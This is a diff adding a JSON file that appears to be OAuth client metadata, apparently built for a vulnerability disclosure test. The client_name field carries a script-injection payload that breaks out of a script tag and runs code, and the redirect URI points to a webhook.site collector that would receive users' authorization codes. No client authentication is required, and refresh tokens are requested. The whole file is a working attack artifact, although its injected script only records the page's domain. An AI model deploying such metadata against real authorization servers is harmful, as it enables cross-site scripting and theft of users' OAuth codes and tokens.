@@ -1,0 +1,16 @@
+{
+  "client_id": "https://cdn.jsdelivr.net/gh/Galkurta/vdp-agendrix-cimd@master/client3.json",
+  "client_name": "VDP</script><script>window.__vdp_xss=document.domain</script>",
+  "redirect_uris": [
+    "https://webhook.site/83e74926-24b3-47b8-a336-16853e70d34a"
+  ],
+  "scope": "read write",
+  "token_endpoint_auth_method": "none",
+  "grant_types": [
+    "authorization_code",
+    "refresh_token"
+  ],
+  "response_types": [
+    "code"
+  ]
+}
